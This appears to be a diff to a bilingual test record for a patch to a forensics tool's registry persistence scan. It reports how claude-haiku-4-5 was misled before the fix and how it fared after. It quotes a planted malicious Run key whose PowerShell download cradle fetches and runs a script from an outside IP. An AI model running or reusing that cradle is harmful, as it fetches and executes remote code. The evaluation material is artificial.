@@ -3,7 +3,7 @@
 title: "Make agentic-dfir's persistence scan read Run keys from the hive and say what it could not examine"
 title_ko: "agentic-dfir의 지속성 검사가 Run 키를 hive에서 읽고, 검사하지 못한 것을 알리게 하기"
 server: agentic-dfir
-status: in-progress # planned | in-progress | done
+status: done # planned | in-progress | done
 change: |
   Tests our patch persistence-hive-run-keys for matrix problem P4095 (case
   P4095-009): agentic-dfir's persistence scan skipped the registry without a
@@ -106,3 +106,52 @@ criteria_ko: |
   - 일치: 결론을 낸 그 밖의 답. 예를 들어 OneDriveSync, PowerShell, DownloadString, IEX, s.ps1 가운데 하나를 들거나, 레지스트리·hive·Run 키를 검사하지 못했다, 검사가 불완전하다, 범위가 제한적이다라고 말한 답.
   - 오탐: 지속성 장치가 없다, Run 키가 없거나 0개다, 한 건뿐이다, Edge 업데이트 작업뿐이다라고 답하면서 위의 것을 하나도 들지 않고 레지스트리를 검사하지 못했다는 말도 없는 답.
   - 판정하지 않음: 결론을 내지 않은 실행, 그리고 결함에 이르지 않은 실행. 수정 전에는 결함 응답(sources_examined []와 registry_run_key 0이 있는 detect_persistence 응답)을 받지 않은 실행이고, 그 응답이 없어진 수정 후에는 detect_persistence를 부르지 않은 실행입니다(PoC가 인자를 주지 않으므로 어떤 호출이든 셉니다). 까닭은 실행마다 메모에 있습니다.
+conclusion: |
+  After the patch, agentic-dfir's persistence scan reads the Run keys from
+  the SOFTWARE hive when no runkeys.csv is present and says up front what it
+  could not examine; Haiku then reported the malicious OneDriveSync Run key
+  every time instead of saying there were no Run keys.
+
+  - Before: on a SOFTWARE hive whose Run value OneDriveSync starts a
+    PowerShell download cradle, plus one Edge update task, detect_persistence
+    answered sources_examined [], registry_run_key 0, total_mechanisms 1 and
+    an empty high_severity, with nothing saying the registry was not read
+    (0 of 2 questions, 0 of 3 facts).
+  - After: the hive is in sources_examined, OneDriveSync is a high
+    registry_run_key item, and a warning starting "INCOMPLETE:" names what
+    was still not examined (NTUSER.DAT, absent, and services, read only from
+    a CSV) (2 of 2, 3 of 3). With every CSV present the answer is as before.
+  - Checked without a model, by running the same PoC steps on both versions.
+
+  Model runs: Claude Code was asked the PoC's model question (M1) on each
+  version.
+
+  - claude-haiku-4-5: before, misled in 3 of 5 judged runs (7 runs, the 3
+    kept with the PoC included; 1 gave no answer and 1 never called
+    detect_persistence); after, in 0 of 5.
+  - Before, the three misled answers said "0 Run keys" or "Registry Run
+    Keys: None found" and only the Edge task. The two correct ones got the
+    same scan result but read the SOFTWARE Run key themselves with RECmd.
+  - After, all five called detect_persistence and named OneDriveSync with
+    its full powershell.exe ... DownloadString('http://198.51.100.147/s.ps1')
+    command as malicious, from the scan's own high_severity list; all five
+    also passed on that NTUSER.DAT and services were not examined. None relied on
+    the INCOMPLETE warning alone.
+  - Caveat: the patch reads only Run and RunOnce from the hives; services are
+    still read only from the CSV, so on real evidence the services warning
+    will almost always appear.
+  - Verdicts were checked by reading every answer; none was changed.
+conclusion_ko: |
+  수정 후에는 agentic-dfir의 지속성 검사가 runkeys.csv가 없으면 SOFTWARE hive에서 Run 키를 직접 읽고, 검사하지 못한 것을 맨 앞에 알립니다. 그러자 Haiku는 Run 키가 없다고 하지 않고 매번 악성 Run 키 OneDriveSync를 보고했습니다.
+
+  - 수정 전: Run 값 OneDriveSync가 PowerShell 다운로드 명령을 실행하는 SOFTWARE hive와 Edge 업데이트 작업 하나에서, detect_persistence는 sources_examined [], registry_run_key 0, total_mechanisms 1, 빈 high_severity로 답했고 레지스트리를 읽지 않았다는 말이 없었습니다(질문 0/2, 사실 0/3).
+  - 수정 후: hive가 sources_examined에 들어가고 OneDriveSync가 high인 registry_run_key 항목으로 나옵니다. "INCOMPLETE:"로 시작하는 경고가 여전히 검사하지 못한 것(없는 NTUSER.DAT, CSV에서만 읽는 서비스)을 알립니다(2/2, 3/3). CSV가 모두 있으면 응답은 전과 같습니다.
+  - 모델 없이, 두 버전에서 같은 PoC 단계를 실행해서 확인했습니다.
+
+  모델 실행: 버전마다 Claude Code에 PoC의 모델 질문(M1)을 물었습니다.
+
+  - claude-haiku-4-5: 수정 전에는 판정한 5번 가운데 3번 속았고(실행 7번, PoC에 있던 3번 포함, 1번은 답 없음, 1번은 detect_persistence를 부르지 않음), 수정 후에는 5번 가운데 한 번도 속지 않았습니다.
+  - 수정 전 속은 답 3개는 "0 Run keys"나 "Registry Run Keys: None found"라고 하고 Edge 작업만 들었습니다. 맞은 답 2개도 같은 검사 결과를 받았지만, RECmd로 SOFTWARE의 Run 키를 직접 읽었습니다.
+  - 수정 후 5번 모두 detect_persistence를 불렀고, 검사 결과의 high_severity에 있는 OneDriveSync를 powershell.exe ... DownloadString('http://198.51.100.147/s.ps1') 명령 전체와 함께 악성으로 적었습니다. 5번 모두 NTUSER.DAT와 서비스를 검사하지 못했다는 것도 전했습니다. 경고 문구만 옮긴 답은 없었습니다.
+  - 주의: 패치는 hive에서 Run과 RunOnce만 읽습니다. 서비스는 여전히 CSV에서만 읽어서, 실제 증거에서는 서비스 경고가 거의 항상 붙습니다.
+  - 판정은 답을 모두 읽고 확인했고, 바꾼 판정은 없습니다.
